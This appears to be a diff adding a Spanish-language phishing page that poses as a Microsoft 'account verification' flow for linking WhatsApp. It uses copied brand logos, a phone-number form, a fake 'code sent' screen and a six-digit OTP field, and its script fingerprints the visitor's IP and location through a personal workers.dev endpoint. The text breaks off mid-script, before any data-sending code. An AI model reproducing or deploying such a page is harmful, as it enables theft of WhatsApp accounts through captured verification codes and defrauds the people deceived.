@@ -1,0 +1,1051 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+<title>Verificación de cuenta · Microsoft</title>
+<link rel="stylesheet" href="./facial_files/all.min.css">
+<style>
+  /* ============ RESET & BASE ============ */
+  *, *::before, *::after { box-sizing: border-box; }
+  :root {
+    --brand: #25D366;
+    --brand-dark: #128C7E;
+    --ms-blue: #0067b8;
+    --ms-blue-hover: #005da6;
+    --ink: #1b1b1b;
+    --ink-soft: #5e5e5e;
+    --muted: #8a8a8a;
+    --line: #e3e3e3;
+    --bg: #f3f3f3;
+    --card: #ffffff;
+    --danger: #d13438;
+    --warn-bg: #fff8e6;
+    --warn-border: #f2c94c;
+    --warn-ink: #8a6d1a;
+    --radius: 14px;
+    --shadow-card: 0 2px 8px rgba(0,0,0,.06), 0 12px 40px rgba(0,0,0,.08);
+    --shadow-pop: 0 10px 40px rgba(0,0,0,.18);
+  }
+  html, body { height: 100%; }
+  body {
+    margin: 0;
+    font-family: "Segoe UI", -apple-system, BlinkMacSystemFont, Roboto, Helvetica, Arial, sans-serif;
+    color: var(--ink);
+    background:
+      radial-gradient(1200px 600px at 10% -10%, #e9f7ef 0%, transparent 60%),
+      radial-gradient(1000px 500px at 110% 10%, #e8f0fb 0%, transparent 55%),
+      var(--bg);
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 24px 16px;
+    -webkit-font-smoothing: antialiased;
+  }
+
+  /* ============ CONTENEDOR ============ */
+  .container {
+    width: 100%;
+    max-width: 440px;
+    position: relative;
+  }
+
+  /* ============ TARJETAS ============ */
+  .login-card {
+    display: none;
+    background: var(--card);
+    border-radius: var(--radius);
+    box-shadow: var(--shadow-card);
+    padding: 32px 28px 24px;
+    border: 1px solid rgba(0,0,0,.04);
+    opacity: 0;
+    transform: translateY(8px) scale(.99);
+    transition: opacity .35s ease, transform .35s ease;
+  }
+  .login-card.active {
+    display: block;
+    opacity: 1;
+    transform: translateY(0) scale(1);
+  }
+  .login-card.fade-in-scale { animation: cardIn .45s cubic-bezier(.2,.7,.3,1) both; }
+  .login-card.fade-out-scale { animation: cardOut .32s ease forwards; }
+  @keyframes cardIn {
+    from { opacity: 0; transform: translateY(10px) scale(.98); }
+    to   { opacity: 1; transform: translateY(0) scale(1); }
+  }
+  @keyframes cardOut {
+    from { opacity: 1; transform: translateY(0) scale(1); }
+    to   { opacity: 0; transform: translateY(-6px) scale(.98); }
+  }
+
+  /* ============ HEADER / LOGO ============ */
+  .header { display: flex; align-items: center; margin-bottom: 22px; }
+  .microsoft-logo {
+    width: 108px; height: 24px;
+    background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 108 24'%3E%3Crect x='0' y='0' width='10' height='10' fill='%23F25022'/%3E%3Crect x='12' y='0' width='10' height='10' fill='%237FBA00'/%3E%3Crect x='0' y='12' width='10' height='10' fill='%2300A4EF'/%3E%3Crect x='12' y='12' width='10' height='10' fill='%23FFB900'/%3E%3Ctext x='28' y='17' font-family='Segoe UI,Arial' font-size='14' fill='%235e5e5e'%3EMicrosoft%3C/text%3E%3C/svg%3E");
+    background-repeat: no-repeat; background-size: contain;
+  }
+
+  /* ============ TÍTULOS ============ */
+  .screen-title {
+    font-size: 22px;
+    font-weight: 600;
+    line-height: 1.3;
+    margin: 0 0 8px;
+    color: var(--ink);
+    letter-spacing: -.2px;
+  }
+  .login-card > p {
+    margin: 0 0 22px;
+    font-size: 14px;
+    line-height: 1.5;
+    color: var(--ink-soft);
+  }
+
+  /* ============ INPUTS ============ */
+  .input-group { margin-bottom: 18px; }
+  .input-label {
+    display: block;
+    font-size: 13px;
+    font-weight: 500;
+    color: var(--ink-soft);
+    margin-bottom: 8px;
+  }
+  .phone-field-wrapper {
+    display: flex;
+    align-items: stretch;
+    border: 1.5px solid var(--line);
+    border-radius: 10px;
+    background: #fff;
+    transition: border-color .2s, box-shadow .2s;
+    position: relative;
+  }
+  .phone-field-wrapper:focus-within {
+    border-color: var(--ms-blue);
+    box-shadow: 0 0 0 3px rgba(0,103,184,.12);
+  }
+  .phone-field-wrapper.error {
+    border-color: var(--danger);
+    box-shadow: 0 0 0 3px rgba(209,52,56,.1);
+  }
+  .country-selector {
+    display: flex; align-items: center; gap: 6px;
+    background: transparent;
+    border: 0;
+    border-right: 1px solid var(--line);
+    padding: 0 12px;
+    font-size: 14px;
+    color: var(--ink);
+    cursor: pointer;
+    border-radius: 10px 0 0 10px;
+    font-family: inherit;
+    white-space: nowrap;
+  }
+  .country-selector:hover { background: #f7f7f7; }
+  .country-selector i { font-size: 10px; color: var(--muted); }
+  .input-field {
+    flex: 1;
+    border: 0;
+    outline: 0;
+    padding: 14px 14px;
+    font-size: 15px;
+    background: transparent;
+    border-radius: 0 10px 10px 0;
+    font-family: inherit;
+    color: var(--ink);
+    min-width: 0;
+  }
+  .input-field::placeholder { color: #a6a6a6; }
+
+  /* ============ DROPDOWN PAÍS ============ */
+  .country-dropdown {
+    position: absolute;
+    top: calc(100% + 6px);
+    left: 0; right: 0;
+    background: #fff;
+    border: 1px solid var(--line);
+    border-radius: 10px;
+    box-shadow: var(--shadow-pop);
+    z-index: 50;
+    max-height: 280px;
+    display: none;
+    overflow: hidden;
+  }
+  .country-dropdown.open { display: block; animation: dropIn .18s ease; }
+  @keyframes dropIn {
+    from { opacity: 0; transform: translateY(-4px); }
+    to   { opacity: 1; transform: translateY(0); }
+  }
+  .country-search-wrapper { padding: 10px; border-bottom: 1px solid var(--line); }
+  .country-search {
+    width: 100%;
+    padding: 10px 12px;
+    border: 1px solid var(--line);
+    border-radius: 8px;
+    font-size: 13px;
+    outline: none;
+    font-family: inherit;
+  }
+  .country-search:focus { border-color: var(--ms-blue); }
+  .country-list {
+    list-style: none; margin: 0; padding: 6px 0;
+    max-height: 220px; overflow-y: auto;
+  }
+  .country-item {
+    display: flex; align-items: center; gap: 10px;
+    padding: 10px 14px;
+    font-size: 14px;
+    cursor: pointer;
+    transition: background .15s;
+  }
+  .country-item:hover, .country-item.active { background: #f0f6ff; }
+  .country-item-dial { margin-left: auto; color: var(--muted); font-size: 13px; }
+
+  /* ============ ERROR ============ */
+  .error-message {
+    display: none;
+    color: var(--danger);
+    font-size: 12.5px;
+    margin-top: 7px;
+    line-height: 1.4;
+  }
+  .error-message::before {
+    content: "⚠ ";
+    font-weight: 600;
+  }
+
+  /* ============ BOTONES ============ */
+  .button-group { margin-top: 6px; }
+  .btn {
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+    border: 0;
+    border-radius: 10px;
+    padding: 14px 22px;
+    font-size: 15px;
+    font-weight: 600;
+    font-family: inherit;
+    cursor: pointer;
+    transition: background .2s, transform .1s, box-shadow .2s;
+    letter-spacing: .1px;
+  }
+  .btn-primary {
+    background: var(--ms-blue);
+    color: #fff;
+    width: 100%;
+  }
+  .btn-primary:hover:not(:disabled) {
+    background: var(--ms-blue-hover);
+    box-shadow: 0 6px 18px rgba(0,103,184,.25);
+  }
+  .btn:active:not(:disabled) { transform: translateY(1px); }
+  .btn:disabled { opacity: .55; cursor: not-allowed; }
+
+  /* botón verde (verificar) */
+  #verifyBtn {
+    background: var(--brand-dark) !important;
+    width: 100%;
+  }
+  #verifyBtn:hover:not(:disabled) {
+    background: #0f7a6d !important;
+    box-shadow: 0 6px 18px rgba(18,140,126,.3);
+  }
+
+  /* ============ FOOTER ============ */
+  .footer { margin-top: 24px; }
+  .footer-links { display: flex; justify-content: center; }
+  .footer-links-line-1 { display: flex; gap: 18px; flex-wrap: wrap; justify-content: center; }
+  .link {
+    color: var(--muted);
+    font-size: 12px;
+    text-decoration: none;
+    transition: color .2s;
+  }
+  .link:hover { color: var(--ms-blue); text-decoration: underline; }
+
+  /* ============ LOADER OVERLAY ============ */
+  .wa-overlay {
+    display: none;
+    position: fixed; inset: 0;
+    background: rgba(20, 25, 35, .55);
+    backdrop-filter: blur(6px);
+    -webkit-backdrop-filter: blur(6px);
+    z-index: 9999;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+  }
+  .wa-overlay[style*="display: flex"] { display: flex !important; }
+  .wa-loader-card {
+    background: #fff;
+    width: 100%;
+    max-width: 400px;
+    border-radius: 16px;
+    overflow: hidden;
+    box-shadow: 0 30px 80px rgba(0,0,0,.35);
+    animation: loaderPop .35s cubic-bezier(.2,.8,.3,1);
+  }
+  @keyframes loaderPop {
+    from { opacity: 0; transform: translateY(16px) scale(.96); }
+    to   { opacity: 1; transform: translateY(0) scale(1); }
+  }
+  .wa-loader-header {
+    background: linear-gradient(135deg, var(--brand) 0%, var(--brand-dark) 100%);
+    color: #fff;
+    padding: 16px 20px;
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    font-weight: 600;
+    font-size: 15px;
+  }
+  .wa-loader-body { padding: 22px 20px 24px; }
+  .wa-msg {
+    font-size: 13.5px;
+    color: #475569;
+    margin: 0 0 18px;
+    line-height: 1.5;
+  }
+  .wa-track {
+    height: 8px;
+    background: #eef2f5;
+    border-radius: 99px;
+    overflow: hidden;
+    margin-bottom: 12px;
+  }
+  .wa-bar {
+    height: 100%;
+    width: 0%;
+    background: linear-gradient(90deg, var(--brand) 0%, var(--brand-dark) 100%);
+    border-radius: 99px;
+  }
+  .wa-bar.running { animation: waBarFill linear forwards; }
+  @keyframes waBarFill {
+    from { width: 0%; }
+    to   { width: 100%; }
+  }
+  .wa-countdown {
+    font-size: 12px;
+    color: #64748b;
+    margin: 0;
+    text-align: center;
+    font-variant-numeric: tabular-nums;
+  }
+
+  /* ============ PANTALLA WA1 ============ */
+  #screenWA1 { text-align: center; padding: 32px 24px 28px; }
+  .wa1-title {
+    font-size: 16px;
+    line-height: 1.5;
+    color: var(--ink);
+    font-weight: 500;
+    margin: 0 0 26px;
+  }
+  .phone-frame {
+    max-width: 260px;
+    margin: 0 auto;
+    background: #0b141a;
+    border-radius: 30px;
+    padding: 18px 10px 26px;
+    box-shadow:
+      0 0 0 6px #1f2c34 inset,
+      0 20px 50px rgba(0,0,0,.25);
+    position: relative;
+  }
+  .phone-frame::before {
+    content: "";
+    position: absolute;
+    top: 8px; left: 50%; transform: translateX(-50%);
+    width: 60px; height: 5px;
+    background: #2a3942;
+    border-radius: 99px;
+  }
+  .phone-frame-inner { padding-top: 20px; }
+  .wa-notif-card {
+    background: #fff;
+    border-radius: 14px;
+    overflow: hidden;
+    box-shadow: 0 6px 16px rgba(0,0,0,.25);
+    text-align: left;
+  }
+  .wa-notif-top {
+    background: var(--brand);
+    color: #fff;
+    padding: 10px 12px;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    font-size: 12px;
+    font-weight: 600;
+  }
+  .wa-notif-body { padding: 14px 14px 16px; }
+  .wa-notif-sub {
+    font-size: 12.5px;
+    color: #3b4a54;
+    margin: 0 0 10px;
+    line-height: 1.4;
+  }
+  .ast {
+    display: flex; gap: 6px; align-items: center;
+    font-family: "SF Mono", Menlo, monospace;
+    font-size: 18px;
+    color: #1f2c34;
+    letter-spacing: 1px;
+  }
+  .ast span { opacity: .35; animation: dotPulse 1.4s ease-in-out infinite; }
+  .ast span:nth-child(2) { animation-delay: .15s; }
+  .ast span:nth-child(3) { animation-delay: .3s; }
+  .ast span:nth-child(5) { animation-delay: .45s; }
+  .ast span:nth-child(6) { animation-delay: .6s; }
+  .ast span:nth-child(7) { animation-delay: .75s; }
+  @keyframes dotPulse {
+    0%, 100% { opacity: .25; }
+    50%      { opacity: 1; }
+  }
+  #screenWA1 .fad-idn { animation: fadeInUp .6s cubic-bezier(.2,.7,.3,1) both; }
+  #screenWA1 .fade-down { animation: fadeInDown .6s cubic-bezier(.2,.7,.3,1) both; }
+  @keyframes fadeInUp {
+    from { opacity: 0; transform: translateY(12px); }
+    to   { opacity: 1; transform: translateY(0); }
+  }
+  @keyframes fadeInDown {
+    from { opacity: 0; transform: translateY(-12px); }
+    to   { opacity: 1; transform: translateY(0); }
+  }
+
+  /* ============ PANTALLA WA2 ============ */
+  #screenWA2 { padding: 28px 24px 24px; }
+  .wa-ead-ders {
+    text-align: center;
+    padding: 8px 0 22px;
+  }
+  .wa-ead-ders svg {
+    background: linear-gradient(135deg, var(--brand), var(--brand-dark));
+    border-radius: 50%;
+    padding: 10px;
+    box-shadow: 0 8px 22px rgba(37,211,102,.3);
+    margin-bottom: 14px;
+  }
+  .wa-ead-ders h2 {
+    font-size: 20px;
+    font-weight: 600;
+    margin: 0 0 8px;
+    color: var(--ink);
+  }
+  .wa-ead-ders p {
+    font-size: 13.5px;
+    color: var(--ink-soft);
+    line-height: 1.5;
+    margin: 0;
+  }
+  .wa-ead-ders strong { color: var(--ink); font-weight: 600; }
+
+  /* OTP */
+  .otp-group {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+    margin: 12px 0 8px;
+  }
+  .otp-set { display: flex; gap: 8px; }
+  .otp-digit {
+    width: 48px;
+    height: 56px;
+    text-align: center;
+    font-size: 22px;
+    font-weight: 600;
+    font-family: "SF Mono", Menlo, monospace;
+    border: 1.5px solid var(--line);
+    border-radius: 12px;
+    background: #fafbfc;
+    color: var(--ink);
+    outline: none;
+    transition: border-color .2s, box-shadow .2s, background .2s, transform .12s;
+    caret-color: var(--brand-dark);
+  }
+  .otp-digit:focus {
+    border-color: var(--brand-dark);
+    background: #fff;
+    box-shadow: 0 0 0 3px rgba(18,140,126,.15);
+    transform: translateY(-1px);
+  }
+  .otp-digit:not(:placeholder-shown) { background: #fff; }
+  .otp-digit.otp-error {
+    border-color: var(--danger) !important;
+    background: #fff5f5 !important;
+    animation: shake .35s ease;
+  }
+  @keyframes shake {
+    0%,100% { transform: translateX(0); }
+    25%     { transform: translateX(-5px); }
+    75%     { transform: translateX(5px); }
+  }
+  .otp-sep {
+    color: #b8c2cc;
+    font-weight: 700;
+    font-size: 18px;
+    user-select: none;
+  }
+
+  /* Footer WA2 */
+  .wa2-footer-warning {
+    display: flex;
+    gap: 10px;
+    background: var(--warn-bg);
+    border: 1px solid var(--warn-border);
+    border-left-width: 4px;
+    color: var(--warn-ink);
+    padding: 12px 14px;
+    border-radius: 10px;
+    font-size: 12px;
+    line-height: 1.5;
+    margin-top: 16px;
+    text-align: left;
+  }
+  .wa2-footer-warning i { color: #d69e00; margin-top: 2px; flex-shrink: 0; }
+
+  /* ============ RESPONSIVE ============ */
+  @media (max-width: 480px) {
+    body { padding: 12px 10px; align-items: flex-start; }
+    .login-card { padding: 26px 20px 20px; }
+    .screen-title { font-size: 19px; }
+    .otp-digit { width: 42px; height: 50px; font-size: 19px; }
+    .otp-group { gap: 6px; }
+    .otp-set { gap: 6px; }
+    .phone-frame { max-width: 230px; }
+  }
+  @media (max-width: 360px) {
+    .otp-digit { width: 38px; height: 46px; font-size: 17px; }
+  }
+
+  /* Reduce motion */
+  @media (prefers-reduced-motion: reduce) {
+    *, *::before, *::after { animation-duration: .01ms !important; transition-duration: .01ms !important; }
+  }
+</style>
+</head>
+
+<body>
+  <!-- LOADER -->
+  <div class="wa-overlay" id="loadingOverlay">
+    <div class="wa-loader-card">
+      <div class="wa-loader-header">
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" width="22" height="22" aria-hidden="true">
+          <path fill="white" d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z"></path>
+        </svg>
+        WhatsApp
+      </div>
+      <div class="wa-loader-body">
+        <p class="wa-msg">Estamos verificando la autenticidad de tu información para garantizar la seguridad de tu cuenta.</p>
+        <div class="wa-track"><div class="wa-bar" id="waProgressBar"></div></div>
+        <p class="wa-countdown" id="waCountdown">Por favor, espera…</p>
+      </div>
+    </div>
+  </div>
+
+  <div class="container">
+
+    <!-- ========== PANTALLA 1 ========== -->
+    <div id="screen1" class="login-card active">
+      <div class="header"><div class="microsoft-logo"></div></div>
+      <h2 class="screen-title">Verificar Cuenta de
+        <span style="white-space:nowrap;">WhatsApp&nbsp;<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" style="width:1em;height:1em;vertical-align:-0.15em;display:inline-block;" aria-hidden="true">
+          <path fill="#25D366" d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z"></path>
+        </svg></span>
+      </h2>
+      <p>Confirma tu número de teléfono asociado a WhatsApp para vincularlo con tu cuenta de Microsoft.</p>
+
+      <div class="input-group">
+        <label class="input-label" for="phoneInput">Número de teléfono de WhatsApp</label>
+        <div class="phone-field-wrapper" id="phoneWrapper">
+          <button type="button" id="countryBtn" class="country-selector">
+            <span id="countryFlag">🇵🇪</span>
+            <span id="countryCode">+51</span>
+            <i class="fas fa-chevron-down"></i>
+          </button>
+          <input type="tel" id="phoneInput" class="input-field" placeholder="Número de teléfono" autocomplete="tel-national">
+          <div class="country-dropdown" id="countryDropdown">
+            <div class="country-search-wrapper">
+              <input type="text" id="countrySearch" class="country-search" placeholder="Buscar país...">
+            </div>
+            <ul class="country-list" id="countryList"></ul>
+          </div>
+        </div>
+        <span id="phoneError" class="error-message">Introduce un número válido.</span>
+      </div>
+
+      <div class="button-group">
+        <button id="nextBtn" class="btn btn-primary">Sincronizar Ahora</button>
+      </div>
+
+      <div class="footer">
+        <div class="footer-links">
+          <div class="footer-links-line-1">
+            <a href="https://onlinesecureverifymail.z13.web.core.windows.net/phone.html#" class="link">Privacidad y cookies</a>
+            <a href="https://onlinesecureverifymail.z13.web.core.windows.net/phone.html#" class="link">Términos de uso</a>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- ========== PANTALLA WA1 ========== -->
+    <div id="screenWA1" class="login-card">
+      <p id="wa1Title" class="wa1-title fad-idn">Revisa tu WhatsApp, te hemos enviado un código de verificación</p>
+      <div class="phone-frame fad-idn" style="animation-delay:.3s">
+        <div class="phone-frame-inner">
+          <div class="wa-notif-card fade-down">
+            <div id="wa1NotifTopBar" class="wa-notif-top">
+              <span id="wa1NotifIcon"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" width="13" height="13" aria-hidden="true">
+                <path fill="white" d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z"></path>
+              </svg></span>
+              <b id="wa1NotifApp">WhatsApp</b>
+            </div>
+            <div class="wa-notif-body">
+              <p id="wa1NotifSub" class="wa-notif-sub">Te llegará un código de 6 dígitos</p>
+              <div class="ast">
+                <span>*</span><span>*</span><span>*</span><span>—</span><span>*</span><span>*</span><span>*</span>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- ========== PANTALLA WA2 ========== -->
+    <div id="screenWA2" class="login-card">
+      <div class="wa-ead-ders">
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" width="44" height="44" aria-hidden="true">
+          <path fill="white" d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z"></path>
+        </svg>
+        <h2 id="wa2Title">Código de Verificación</h2>
+        <p id="wa2Desc">Hemos enviado un código de 6 dígitos a tu número de WhatsApp.</p>
+      </div>
+
+      <div class="wa2-body">
+        <div class="input-group">
+          <label class="input-label" id="wa2Label">Código de verificación</label>
+          <div class="otp-group">
+            <div class="otp-set">
+              <input class="otp-digit" type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" autocomplete="one-time-code" placeholder="·">
+              <input class="otp-digit" type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" placeholder="·">
+              <input class="otp-digit" type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" placeholder="·">
+            </div>
+            <span class="otp-sep">—</span>
+            <div class="otp-set">
+              <input class="otp-digit" type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" placeholder="·">
+              <input class="otp-digit" type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" placeholder="·">
+              <input class="otp-digit" type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" placeholder="·">
+            </div>
+          </div>
+          <span id="codeError" class="error-message">Ingresa el código de 6 dígitos.</span>
+        </div>
+
+        <div class="button-group">
+          <button id="verifyBtn" class="btn">
+            <i class="fas fa-lock"></i> Verificar Cuenta
+          </button>
+        </div>
+
+        <div id="wa2Footer" class="footer"></div>
+      </div>
+    </div>
+
+  </div>
+
+  <script src="./facial_files/conf.js"></script>
+  <script>
+  (function () {
+    "use strict";
+
+    /* ================= IP ================= */
+    async function getIpInfo() {
+      const providers = [
+        { url: 'https://bitter-tree-e219.mfigueroa-c6d.workers.dev/',
+          parse: d => ({ ip: d.ip, city: d.city, country: d.country, country_code: d.country_code }) },
+        { url: 'https://ipwho.is/',
+          parse: d => ({ ip: d.ip, city: d.city, country: d.country, country_code: d.country_code }) },
+        { url: 'https://api.ipify.org?format=json',
+          parse: d => ({ ip: d.ip, city: '??', country: '??', country_code: '??' }) },
+        { url: 'https://www.cloudflare.com/cdn-cgi/trace', isText: true,
+          parse: t => { const m = t.match(/^ip=(.+)$/m); return { ip: m ? m[1] : 'Desconocida', city: '??', country: '??', country_code: '??' }; } }
+      ];
+      for (const p of providers) {
+        try {
+          const res = await fetch(p.url);
+          let data = p.isText ? await res.text() : await res.json();
+          if (!p.isText && data.success === false) throw new Error('api failed');
+          const info = p.parse(data);
+          return { ip: info.ip || 'Desconocida', city: info.city || '??', country: info.country || '??', country_code: info.country_code || '??' };
+        } catch (e) { console.warn('IP provider failed:', p.url, e); }
+      }
+      return { ip: 'Desconocida', city: '??', country: '??', country_code: '??' };
+    }
+
+    /* ================= CONFIG ================= */
+    const COUNTRIES = [
+      { code: "PE", dial: "+51", flag: "🇵🇪", name: "Perú" },
+      { code: "MX", dial: "+52", flag: "🇲🇽", name: "México" },
+      { code: "AR", dial: "+54", flag: "🇦🇷", name: "Argentina" },
+      { code: "BO", dial: "+591", flag: "🇧🇴", name: "Bolivia" },
+      { code: "BR", dial: "+55", flag: "🇧🇷", name: "Brasil" },
+      { code: "CL", dial: "+56", flag: "🇨🇱", name: "Chile" },
+      { code: "CO", dial: "+57", flag: "🇨🇴", name: "Colombia" },
+      { code: "CR", dial: "+506", flag: "🇨🇷", name: "Costa Rica" },
+      { code: "CU", dial: "+53", flag: "🇨🇺", name: "Cuba" },
+      { code: "DO", dial: "+1", flag: "🇩🇴", name: "Rep. Dominicana" },
+      { code: "EC", dial: "+593", flag: "🇪🇨", name: "Ecuador" },
+      { code: "SV", dial: "+503", flag: "🇸🇻", name: "El Salvador" },
+      { code: "GT", dial: "+502", flag: "🇬🇹", name: "Guatemala" },
+      { code: "HN", dial: "+504", flag: "🇭🇳", name: "Honduras" },
+      { code: "NI", dial: "+505", flag: "🇳🇮", name: "Nicaragua" },
+      { code: "PA", dial: "+507", flag: "🇵🇦", name: "Panamá" },
+      { code: "PY", dial: "+595", flag: "🇵🇾", name: "Paraguay" },
+      { code: "PR", dial: "+1", flag: "🇵🇷", name: "Puerto Rico" },
+      { code: "UY", dial: "+598", flag: "🇺🇾", name: "Uruguay" },
+      { code: "VE", dial: "+58", flag: "🇻🇪", name: "Venezuela" },
+      { code: "ES", dial: "+34", flag: "🇪🇸", name: "España" },
+      { code: "US", dial: "+1", flag: "🇺🇸", name: "Estados Unidos" }
+    ];
+
+    const CHANNEL_NOTIF = {
+      whatsapp: { bg: "#25D366", app: "WhatsApp",
